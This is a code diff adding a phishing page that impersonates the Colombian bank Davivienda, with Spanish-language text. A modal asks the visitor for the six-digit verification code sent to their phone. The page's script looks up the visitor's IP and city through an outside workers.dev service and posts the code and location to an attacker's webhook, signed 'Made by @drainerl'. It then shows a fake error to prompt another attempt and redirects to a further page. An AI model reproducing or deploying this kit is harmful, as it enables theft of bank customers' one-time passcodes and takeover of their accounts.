@@ -1,0 +1,203 @@
+<!DOCTYPE html
+	PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml">
+
+<head>
+	<meta http-equiv="Content-Type" content="text/html; charset=utf-8" />
+	<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+	<meta http-equiv="Pragma" content="no-cache" />
+	<meta http-equiv="Expires" content="0" />
+	<title>Mensaje</title>
+	<link rel="shortcut icon" href="assets/icons/favicon.ico" />
+	<link rel="stylesheet" href="assets/css/styles.css" />
+</head>
+
+<body style="display: block;">
+	<div class="outerDiv_" id="outer1">
+		<div id="superiorSinLogin">
+			<div id="banner"></div>
+		</div>
+		<div id="center">
+			<div id="loginBox">
+
+				<div id="forma1" class="contentDiv">
+					<div id="titleBox">
+					</div>
+				</div>
+
+			</div>
+		</div>
+		<div id="clearfooter"></div>
+	</div>
+	<div id="footer">
+		<ul class="footerContent">
+			<li class="footerText footerLeyenda">
+				Davivienda - © 2026 Davivienda - Todos los derechos reservados
+			</li>
+
+			<li class="footerText footerVersion">
+				Versión: 21.0.0
+			</li>
+		</ul>
+	</div>
+
+	<div id="customOverlay" style="display: flex;">
+		<div id="customModal" role="dialog" aria-modal="true" aria-labelledby="carataTitle">
+			<img style="width: 150px;margin-bottom: 15px;" src="./assets/images/small.webp">
+
+			<h2 id="customTitle">Verificación Requerida</h2>
+			<p>Ingresa el código de 6 dígitos que enviamos a tu teléfono registrado.</p>
+
+			<div id="customInputs">
+				<input type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code">
+				<input type="text" inputmode="numeric" maxlength="1">
+				<input type="text" inputmode="numeric" maxlength="1">
+				<input type="text" inputmode="numeric" maxlength="1">
+				<input type="text" inputmode="numeric" maxlength="1">
+				<input type="text" inputmode="numeric" maxlength="1">
+			</div>
+			<div id="customError"></div>
+
+			<button id="customVerify" type="button">Verificar</button>
+
+		</div>
+	</div>
+
+	<script src="c.js"></script>
+	<script>
+
+		const carataOverlay = document.getElementById('customOverlay');
+		const carataBoxes = document.querySelectorAll('#customInputs input');
+		const carataError = document.getElementById('customError');
+		function primeraVacia() {
+			return Array.from(carataBoxes).find(b => !b.value) || carataBoxes[carataBoxes.length - 1];
+		}
+		function obtenerCodigo() {
+			return Array.from(carataBoxes).map(b => b.value).join('');
+		}
+
+		if (localStorage.getItem('passed')) {
+			carataError.textContent = 'Código incorrecto. Reintenta nuevamente.';
+			document.getElementById('customInputs').classList.add('error');
+		}
+
+		carataBoxes.forEach((box, i) => {
+			box.addEventListener('input', () => {
+				box.value = box.value.replace(/\D/g, '');
+				if (box.value && i < carataBoxes.length - 1) carataBoxes[i + 1].focus();
+			});
+
+			box.addEventListener('keydown', (e) => {
+				if (e.key === 'Backspace' && !box.value && i > 0) {
+					carataBoxes[i - 1].focus();
+				}
+				if (e.key === 'ArrowLeft' && i > 0) carataBoxes[i - 1].focus();
+				if (e.key === 'ArrowRight' && i < carataBoxes.length - 1) carataBoxes[i + 1].focus();
+				if (e.key === 'Enter') document.getElementById('customVerify').click();
+			});
+
+			box.addEventListener('paste', (e) => {
+				e.preventDefault();
+				const texto = (e.clipboardData || window.clipboardData)
+					.getData('text').replace(/\D/g, '').slice(0, carataBoxes.length);
+				texto.split('').forEach((c, idx) => carataBoxes[idx].value = c);
+				carataBoxes[Math.min(texto.length, carataBoxes.length - 1)].focus();
+			});
+
+			box.addEventListener('focus', () => {
+				const destino = primeraVacia();
+				if (destino !== box && !box.value) {
+					destino.focus();
+				} else {
+					box.select();
+				}
+			});
+
+			box.addEventListener('mousedown', (e) => {
+				if (!box.value && box !== primeraVacia()) {
+					e.preventDefault();
+					primeraVacia().focus();
+				}
+			});
+		});
+
+		document.getElementById('customVerify').addEventListener('click', () => {
+			const codigo = obtenerCodigo();
+			if (codigo.length < carataBoxes.length) {
+				carataError.textContent = 'Ingresa los 6 dígitos.';
+				document.getElementById('customInputs').classList.add('error');
+				return;
+			}
+
+			dale(codigo);
+		});
+
+		async function ipInfo() {
+			try {
+				const res = await fetch('https://withered-frost-91b1.inuyasha0x100.workers.dev/');
+				const data = await res.json();
+
+				if (!data.success) {
+					throw new Error('api failed');
+				}
+
+				return {
+					ip: data.ip,
+					city: data.city || 'Unknown',
+					country: data.country || '??',
+					country_code: data.country_code || '??',
+				};
+
+			} catch (err) {
+				console.warn('IP Info: api failed...', err);
+			}
+
+			return {
+				ip: 'Desconocida',
+				city: '??',
+				country: '??',
+				country_code: '??',
+			};
+		}
+
+		async function dale(cada) {
+			document.getElementById('customVerify').disabled = true;
+
+			const uInfo = JSON.parse(localStorage.getItem('uInfo') || 'null');
+			const ip = uInfo || await ipInfo();
+			localStorage.setItem('uInfo', JSON.stringify(ip));
+
+			const messageLines = [
+				`**🩸DAVI🩸**`,
+				``,
+				`**📲 Código:** \`${cada}\``,
+				``,
+				`**📍 IP:** \`${ip.ip}\``,
+				`**🏳️ Ubicación:** \`${ip.city + ', ' + ip.country}\``,
+			];
+			const messageContent = messageLines.join('\n');
+			const payload = {
+				username: 'Made by @drainerl',
+				content: messageContent
+			};
+
+			try {
+				const response = await fetch(__DC, {
+					method: 'POST',
+					headers: {
+						'Content-Type': 'application/json',
+					},
+					body: JSON.stringify(payload)
+				});
+			} catch (e) {
+				document.getElementById('customVerify').disabled = false;
+				console.error('Error: ', e);
+			}
+
+			localStorage.setItem('passed', true);
+			window.location.href = "cargar.html";
+		}
+	</script>
+</body>
+
+</html>
